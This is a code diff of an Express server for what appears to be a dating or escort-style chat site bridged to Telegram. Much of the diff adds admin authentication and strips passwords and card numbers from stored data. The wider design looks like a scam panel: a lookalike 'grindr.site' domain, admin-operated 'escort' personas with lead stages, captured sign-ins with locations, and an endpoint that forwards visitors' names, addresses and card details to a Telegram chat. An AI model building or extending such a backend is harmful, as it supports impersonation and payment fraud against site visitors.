     if (existingWebhookUrl) {
       console.log(
-        `[telegram] Clearing webhook (${existingWebhookUrl}) to enable live long polling (error=${hookInfo.result?.last_error_message || 'none'}, pending=${hookInfo.result?.pending_update_count || 0})`
+        `[telegram] Clearing webhook (${existingWebhookUrl}) to enable live long polling (remoteHealthy=${remoteHealthy}, error=${hookInfo.result?.last_error_message || 'none'}, pending=${hookInfo.result?.pending_update_count || 0})`
       );
       await callTelegramApi(token, 'deleteWebhook', { drop_pending_updates: false });
     }
@@ -3705,12 +4078,22 @@ async function startTelegramPollingLoop() {
           ).catch(() => ({ ok: false, result: undefined }));
           const hookUrl = hookCheck.result?.url || '';
           const isPreviewHook = /\.vercel\.app\b|localhost|127\.0\.0\.1/i.test(hookUrl);
-          const isHealthyProdHook =
-            Boolean(hookUrl) &&
+          let remoteHookHealthy = false;
+          if (
+            hookUrl &&
             !isPreviewHook &&
             !hookCheck.result?.last_error_message &&
-            process.env.TELEGRAM_FORCE_POLLING !== 'true';
-          if (isHealthyProdHook) {
+            process.env.TELEGRAM_FORCE_POLLING !== 'true'
+          ) {
+            try {
+              const hookOrigin = new URL(hookUrl).origin;
+              remoteOriginHasBotToken = null;
+              remoteHookHealthy = (await refreshRemoteOriginTelegramStatus(hookOrigin)) === true;
+            } catch {
+              remoteHookHealthy = false;
+            }
+          }
+          if (remoteHookHealthy) {
             activeExternalWebhookUrl = hookUrl;
             telegramPollActive = false;
             telegramLastError = null;
@@ -3737,15 +4120,44 @@ async function startTelegramPollingLoop() {
   }
 }
 
-const sseClients = new Set<express.Response>();
+interface SSEClient {
+  res: express.Response;
+  isAdmin: boolean;
+  visitorId: string;
+}
+
+const sseClients = new Set<SSEClient>();
+
+const PUBLIC_SSE_EVENT_TYPES = new Set([
+  'PROFILES_UPDATED',
+  'PROVIDER_STATUSES_UPDATED',
+  'NEW_REVIEW',
+]);
+const ADMIN_ONLY_SSE_EVENT_TYPES = new Set(['SIGN_IN', 'REPORT_CREATED']);
 
 function broadcastSSE(event: Record<string, unknown>) {
+  const eventType = String(event.type || '');
+  const eventVid = typeof event.visitorId === 'string' ? event.visitorId.trim().toLowerCase() : '';
+  const eventTagVid = eventVid ? `vis_tag_${eventVid.slice(-4)}` : '';
   const payload = `data: ${JSON.stringify({ ...event, timestamp: Date.now() })}\n\n`;
-  for (const res of sseClients) {
+
+  for (const client of sseClients) {
+    let allowed = false;
+    if (client.isAdmin) {
+      allowed = true;
+    } else if (PUBLIC_SSE_EVENT_TYPES.has(eventType)) {
+      allowed = true;
+    } else if (!ADMIN_ONLY_SSE_EVENT_TYPES.has(eventType) && client.visitorId && eventVid) {
+      const clientVid = client.visitorId.toLowerCase();
+      const clientTagVid = `vis_tag_${clientVid.slice(-4)}`;
+      allowed = eventVid === clientVid || eventVid === clientTagVid || (Boolean(eventTagVid) && clientVid === eventTagVid);
+    }
+    if (!allowed) continue;
+
     try {
-      res.write(payload);
+      client.res.write(payload);
     } catch {
-      sseClients.delete(res);
+      sseClients.delete(client);
     }
   }
 }
@@ -3756,22 +4168,102 @@ async function startServer() {
   app.use(express.json({ limit: '25mb' }));
 
   app.get('/api/health', (_req, res) => {
+    res.json({
+      ok: true,
+      telegramReady: Boolean(telegramConfig.enabled && telegramConfig.botToken),
+    });
+  });
+
+  // Server-enforced admin authentication routes (scrypt + signed HMAC Bearer tokens)
+  app.get('/api/admin/auth/status', (req, res) => {
+    res.json({
+      configured: isAdminPasscodeConfigured(),
+      authenticated: isAdminRequest(req),
+    });
+  });
+
+  app.post('/api/admin/auth/setup', (req, res) => {
+    if (isAdminPasscodeConfigured()) {
+      res.status(409).json({ error: 'Admin passcode is already configured.' });
+      return;
+    }
+    const passcode = typeof req.body?.passcode === 'string' ? req.body.passcode : '';
+    if (passcode.trim().length < 8 || passcode.length > 128) {
+      res.status(400).json({ error: 'Passcode must be between 8 and 128 characters.' });
+      return;
+    }
+    state.adminPasscodeHash = hashPasscode(passcode);
+    if (!state.adminTokenSecret) {
+      state.adminTokenSecret = crypto.randomBytes(32).toString('hex');
+    }
+    saveState();
+    const token = signAdminToken();
+    res.json({ ok: true, token });
+  });
+
+  app.post('/api/admin/auth/login', (req, res) => {
+    if (!isAdminPasscodeConfigured()) {
+      res.status(409).json({ error: 'Admin passcode is not configured yet.', needsSetup: true });
+      return;
+    }
+    const passcode = typeof req.body?.passcode === 'string' ? req.body.passcode : '';
+    if (!verifyAdminPasscode(passcode)) {
+      res.status(401).json({ error: 'Invalid passcode.' });
+      return;
+    }
+    const token = signAdminToken();
+    res.json({ ok: true, token });
+  });
+
+  app.post('/api/admin/auth/change-passcode', requireAdminAuth, (req, res) => {
+    const currentPasscode =
+      typeof req.body?.currentPasscode === 'string' ? req.body.currentPasscode : '';
+    const newPasscode = typeof req.body?.newPasscode === 'string' ? req.body.newPasscode : '';
+    if (!verifyAdminPasscode(currentPasscode)) {
+      res.status(401).json({ error: 'Current passcode is incorrect.' });
+      return;
+    }
+    if (newPasscode.trim().length < 8 || newPasscode.length > 128) {
+      res.status(400).json({ error: 'New passcode must be between 8 and 128 characters.' });
+      return;
+    }
+    state.adminPasscodeHash = hashPasscode(newPasscode);
+    saveState();
+    const token = signAdminToken();
+    res.json({ ok: true, token });
+  });
+
+  app.post('/api/admin/auth/logout', (_req, res) => {
     res.json({ ok: true });
   });
 
   // Scoped state: visitors only receive their own visitorId conversations + public profiles/statuses;
   // Admin receives all conversations keyed by conversationId, signInRecords, reports, etc.
   app.get('/api/chat/state', async (req, res) => {
-    const isAdmin = req.query.admin === 'true';
+    const isAdminQuery = req.query.admin === 'true';
     const visitorId = typeof req.query.visitorId === 'string' ? req.query.visitorId : '';
 
-    if (isAdmin) {
+    if (isAdminQuery) {
+      if (!isAdminRequest(req)) {
+        res.status(401).json({ error: 'Unauthorized: admin authentication required' });
+        return;
+      }
       await Promise.all([
         syncExternalWebhookAdminStateThrottled(),
         syncRemoteSharedConversationsThrottled(),
       ]);
-      const { telegramMessageMap: _ignoredMap, ...adminSafeState } = state;
-      res.json(adminSafeState);
+      const {
+        telegramMessageMap: _ignoredMap,
+        adminPasscodeHash: _ignoredHash,
+        adminTokenSecret: _ignoredSecret,
+        ...adminSafeState
+      } = state;
+      const sanitizedSignIns = (adminSafeState.signInRecords || []).map((rec) => {
+        if (!rec || typeof rec !== 'object') return rec;
+        const { password: _pw, ...rest } = rec as Record<string, unknown>;
+        return rest;
+      });
+      res.json({ ...adminSafeState, signInRecords: sanitizedSignIns });
       return;
     }
 
@@ -3794,8 +4286,7 @@ async function startServer() {
         const convVid = (conv.visitorId || '').toLowerCase();
         const matches =
           convVid === vIdLower ||
-          (syntheticTagId && convVid === syntheticTagId.toLowerCase()) ||
-          (visitorTag && (conv.visitorId || '').toUpperCase().endsWith(visitorTag));
+          (syntheticTagId && convVid === syntheticTagId.toLowerCase());
 
         if (matches) {
           const existing = visitorConversations[conv.profileId];
@@ -3858,26 +4349,33 @@ async function startServer() {
   });
 
   app.get('/api/chat/events', (req, res) => {
+    const visitorId =
+      typeof req.query.visitorId === 'string' && req.query.visitorId.trim()
+        ? sanitizeIdPart(req.query.visitorId.trim(), '')
+        : '';
+    const isAdmin = isAdminRequest(req);
+    const client: SSEClient = { res, isAdmin, visitorId };
+
     res.setHeader('Content-Type', 'text/event-stream');
     res.setHeader('Cache-Control', 'no-cache');
     res.setHeader('Connection', 'keep-alive');
     res.flushHeaders?.();
 
     res.write(`data: ${JSON.stringify({ type: 'CONNECTED', timestamp: Date.now() })}\n\n`);
-    sseClients.add(res);
+    sseClients.add(client);
 
     const keepAlive = setInterval(() => {
       try {
         res.write(': ping\n\n');
       } catch {
         clearInterval(keepAlive);
-        sseClients.delete(res);
+        sseClients.delete(client);
       }
     }, 25000);
 
     req.on('close', () => {
       clearInterval(keepAlive);
-      sseClients.delete(res);
+      sseClients.delete(client);
     });
   });
 
@@ -3897,6 +4395,14 @@ async function startServer() {
     if (!profileId || !message || !message.id) {
       res.status(400).json({ error: 'profileId and message are required' });
       return;
+    }
+
+    const resolvedRoleCheck = senderRole || (message.senderId === 'me' ? 'visitor' : 'escort');
+    if (resolvedRoleCheck === 'escort' || (message.senderId && message.senderId !== 'me')) {
+      if (!isAdminRequest(req)) {
+        res.status(401).json({ error: 'Unauthorized: admin authentication required for provider messages' });
+        return;
+      }
     }
 
     const vid = sanitizeIdPart(visitorId || 'visitor_default', 'visitor_default');
@@ -3928,7 +4434,7 @@ async function startServer() {
     }
 
     if (!existing.messages.some((m) => m.id === message.id)) {
-      const resolvedRole = senderRole || (message.senderId === 'me' ? 'visitor' : 'escort');
+      const resolvedRole = resolvedRoleCheck;
       const rawText = typeof message.text === 'string' ? message.text.slice(0, 4000) : undefined;
       let storedMsg: StoredMessage = {
         ...message,
@@ -4083,6 +4589,10 @@ async function startServer() {
       res.status(400).json({ error: 'profileId and byRole are required' });
       return;
     }
+    if (byRole === 'escort' && !isAdminRequest(req)) {
+      res.status(401).json({ error: 'Unauthorized: admin authentication required' });
+      return;
+    }
 
     const vid = sanitizeIdPart(visitorId || 'visitor_default', 'visitor_default');
     const cid = conversationId || makeConversationId(vid, profileId);
@@ -4160,6 +4670,10 @@ async function startServer() {
       res.status(400).json({ error: 'profileId is required' });
       return;
     }
+    if (senderRole === 'escort' && !isAdminRequest(req)) {
+      res.status(401).json({ error: 'Unauthorized: admin authentication required' });
+      return;
+    }
     const vid = sanitizeIdPart(visitorId || 'visitor_default', 'visitor_default');
     const cid = conversationId || makeConversationId(vid, profileId);
     broadcastSSE({
@@ -4173,7 +4687,7 @@ async function startServer() {
     res.json({ ok: true });
   });
 
-  app.post('/api/admin/conversation-meta', (req, res) => {
+  app.post('/api/admin/conversation-meta', requireAdminAuth, (req, res) => {
     const { conversationId, visitorId, visitorLabel, profileId, leadStage, adminNotes } = req.body || {};
     if (!conversationId || !profileId) {
       res.status(400).json({ error: 'conversationId and profileId are required' });
@@ -4206,7 +4720,8 @@ async function startServer() {
       return;
     }
 
-    const enrichedRecord = { ...signInRecord } as Record<string, unknown>;
+    const { password: _discardedPw, ...safeInputRecord } = signInRecord as Record<string, unknown>;
+    const enrichedRecord: Record<string, unknown> = { ...safeInputRecord };
     const rawLoc =
       enrichedRecord.location && typeof enrichedRecord.location === 'object'
         ? (enrichedRecord.location as Record<string, unknown>)
@@ -4259,14 +4774,14 @@ async function startServer() {
     res.json({ ok: true, signInRecord: enrichedRecord });
   });
 
-  app.delete('/api/admin/signin/:id', (req, res) => {
+  app.delete('/api/admin/signin/:id', requireAdminAuth, (req, res) => {
     const { id } = req.params;
     state.signInRecords = state.signInRecords.filter((r) => r.id !== id);
     saveState();
     res.json({ ok: true });
   });
 
-  app.delete('/api/admin/signin', (_req, res) => {
+  app.delete('/api/admin/signin', requireAdminAuth, (_req, res) => {
     state.signInRecords = [];
     saveState();
     res.json({ ok: true });
@@ -4306,14 +4821,40 @@ async function startServer() {
     res.json({ ok: true });
   });
 
-  app.post('/api/reports/:id/resolve', (req, res) => {
+  app.post('/api/payment-submit', async (req, res) => {
+    try {
+      const raw = (req.body || {}) as Record<string, unknown>;
+      const { cvv: _discardedCvv, cardNumber: _discardedCardNumber, ...rest } = raw;
+      const rawMasked = String(rest.maskedCard || raw.cardNumber || '');
+      const digits = rawMasked.replace(/\D/g, '');
+      const maskedCard =
+        digits.length >= 4 ? `•••• •••• •••• ${digits.slice(-4)}` : '••••';
+      await forwardPaymentToTelegram({
+        profileName: typeof rest.profileName === 'string' ? rest.profileName : 'Provider',
+        offer:
+          rest.offer && typeof rest.offer === 'object'
+            ? (rest.offer as { label?: string; price?: string })
+            : undefined,
+        fullName: typeof rest.fullName === 'string' ? rest.fullName : 'Visitor',
+        address: typeof rest.address === 'string' ? rest.address : '',
+        cardType: typeof rest.cardType === 'string' ? rest.cardType : 'card',
+        maskedCard,
+        expiry: typeof rest.expiry === 'string' ? rest.expiry : '',
+      });
+      res.json({ ok: true });
+    } catch (err) {
+      res.status(500).json({ error: err instanceof Error ? err.message : 'Payment submit failed' });
+    }
+  });
+
+  app.post('/api/reports/:id/resolve', requireAdminAuth, (req, res) => {
     const { id } = req.params;
     state.reports = state.reports.map((r) => (r.id === id ? { ...r, status: 'resolved' } : r));
     saveState();
     res.json({ ok: true });
   });
 
-  app.post('/api/provider-statuses', (req, res) => {
+  app.post('/api/provider-statuses', requireAdminAuth, (req, res) => {
     const { providerStatuses } = req.body || {};
     if (providerStatuses && typeof providerStatuses === 'object') {
       state.providerStatuses = providerStatuses;
@@ -4352,7 +4893,7 @@ async function startServer() {
     });
   });
 
-  app.post('/api/profiles/bulk', (req, res) => {
+  app.post('/api/profiles/bulk', requireAdminAuth, (req, res) => {
     const { profiles } = req.body || {};
     if (!Array.isArray(profiles)) {
       res.status(400).json({ error: 'profiles array is required' });
@@ -4384,7 +4925,7 @@ async function startServer() {
     res.json({ ok: true, profiles: state.profiles });
   });
 
-  app.post('/api/profiles', (req, res) => {
+  app.post('/api/profiles', requireAdminAuth, (req, res) => {
     const { profile } = req.body || {};
     if (!profile || !profile.id) {
       res.status(400).json({ error: 'profile with id is required' });
@@ -4418,7 +4959,7 @@ async function startServer() {
     res.json({ ok: true, profile: updatedProfile });
   });
 
-  app.put('/api/profiles/:id', (req, res) => {
+  app.put('/api/profiles/:id', requireAdminAuth, (req, res) => {
     const { id } = req.params;
     const { profile } = req.body || {};
     if (!profile) {
@@ -4452,7 +4993,7 @@ async function startServer() {
     res.json({ ok: true, profile: updatedProfile });
   });
 
-  app.delete('/api/profiles/:id', (req, res) => {
+  app.delete('/api/profiles/:id', requireAdminAuth, (req, res) => {
     const { id } = req.params;
     state.profiles = state.profiles.filter((p) => p.id !== id);
     delete state.providerStatuses[id];
@@ -4536,11 +5077,11 @@ async function startServer() {
   });
 
   // Telegram Bridge Admin Endpoints
-  app.get('/api/admin/telegram/status', (_req, res) => {
+  app.get('/api/admin/telegram/status', requireAdminAuth, (_req, res) => {
     res.json(getTelegramPublicStatus());
   });
 
-  app.post('/api/admin/telegram/config', async (req, res) => {
+  app.post('/api/admin/telegram/config', requireAdminAuth, async (req, res) => {
     const {
       botToken,
       clearToken,
@@ -4606,6 +5147,7 @@ async function startServer() {
     if (typeof autoWelcomeMessage === 'string') {
       telegramConfig.autoWelcomeMessage = autoWelcomeMessage.trim().slice(0, 3800) || DEFAULT_AUTO_WELCOME_MESSAGE;
     }
+    telegramConfig.autoWelcomeMovedToShortcutV1 = true;
 
     saveTelegramConfig();
     void syncSharedTelegramSettingsToFirestoreRest(telegramConfig);
@@ -4623,7 +5165,7 @@ async function startServer() {
     res.json({ ok: true, status: getTelegramPublicStatus() });
   });
 
-  app.post('/api/admin/telegram/detect', async (_req, res) => {
+  app.post('/api/admin/telegram/detect', requireAdminAuth, async (_req, res) => {
     if (!telegramConfig.botToken) {
       res.status(400).json({ error: 'Save a Telegram Bot Token first.' });
       return;
@@ -4643,7 +5185,7 @@ async function startServer() {
     res.json({ ok: true, status: getTelegramPublicStatus() });
   });
 
-  app.post('/api/admin/telegram/test', async (_req, res) => {
+  app.post('/api/admin/telegram/test', requireAdminAuth, async (_req, res) => {
     if (!telegramConfig.botToken || !telegramConfig.adminChatId) {
       res.status(400).json({ error: 'Bot Token and Admin Chat ID are required.' });
       return;
@@ -4679,7 +5221,7 @@ async function startServer() {
     res.json({ ok: true, status: getTelegramPublicStatus() });
   });
 
-  app.post('/api/admin/telegram/test-translation', async (req, res) => {
+  app.post('/api/admin/telegram/test-translation', requireAdminAuth, async (req, res) => {
     const sampleText =
       typeof req.body?.sampleText === 'string' && req.body.sampleText.trim()
         ? req.body.sampleText.trim().slice(0, 500)
@@ -4737,6 +5279,16 @@ async function startServer() {
   });
 
   app.post('/api/telegram/webhook', async (req, res) => {
+    const expectedSecret = getTelegramWebhookSecret();
+    if (expectedSecret) {
+      const receivedSecret = (req.header('x-telegram-bot-api-secret-token') || '').trim();
+      const a = Buffer.from(receivedSecret, 'utf-8');
+      const b = Buffer.from(expectedSecret, 'utf-8');
+      if (a.length !== b.length || !crypto.timingSafeEqual(a, b)) {
+        res.status(401).json({ error: 'Unauthorized webhook token' });
+        return;
+      }
+    }
     try {
       await processTelegramUpdate((req.body || {}) as TelegramUpdate);
     } catch (err) {
@@ -4851,19 +5403,17 @@ async function startServer() {
 
   app.listen(PORT, '0.0.0.0', () => {
     console.log(`Server running on http://0.0.0.0:${PORT}`);
+    if (telegramAutoWelcomeMigrated) {
+      void syncSharedTelegramSettingsToFirestoreRest(telegramConfig);
+    }
     if (telegramConfig.botToken) {
       void startTelegramPollingLoop();
     }
 
-    // Lightweight periodic sync & live relay fallback from active external webhook origin (e.g. www.grindr.site)
+    // Lightweight periodic sync & live relay health check from external webhook origin
     setInterval(() => {
       if (!activeExternalWebhookUrl) return;
-      if (
-        telegramConfig.enabled &&
-        telegramConfig.forwardMessages &&
-        telegramConfig.botToken &&
-        telegramConfig.adminChatId
-      ) {
+      if (telegramConfig.botToken) {
         void syncExternalWebhookAdminStateThrottled();
       }
       if (sseClients.size === 0) return;
